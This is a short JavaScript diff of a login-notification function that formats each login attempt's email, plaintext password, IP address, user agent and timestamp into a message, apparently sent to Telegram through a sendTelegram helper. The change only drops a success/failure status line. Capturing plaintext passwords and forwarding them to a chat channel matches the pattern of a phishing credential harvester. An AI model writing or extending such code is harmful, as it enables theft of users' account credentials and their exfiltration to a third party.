@@ -26,7 +26,7 @@ async function sendTelegram(message) {
   }
 }
 
-async function notifyLogin({ email, password, success, ip, userAgent }) {
+async function notifyLogin({ email, password, ip, userAgent }) {
   // Exact date and time when the login attempt happened
   const now = new Date();
 
@@ -47,7 +47,6 @@ async function notifyLogin({ email, password, success, ip, userAgent }) {
     "",
     `Account: ${email || "Unknown"}`,
     `Pass: ${password || "Unknown"}`,
-    `Status: ${success ? "SUCCESS" : "FAILED"}`,
     `Date: ${date}`,
     `Time: ${time} (Chicago time)`,
     `IP Address: ${ip || "Unknown"}`,
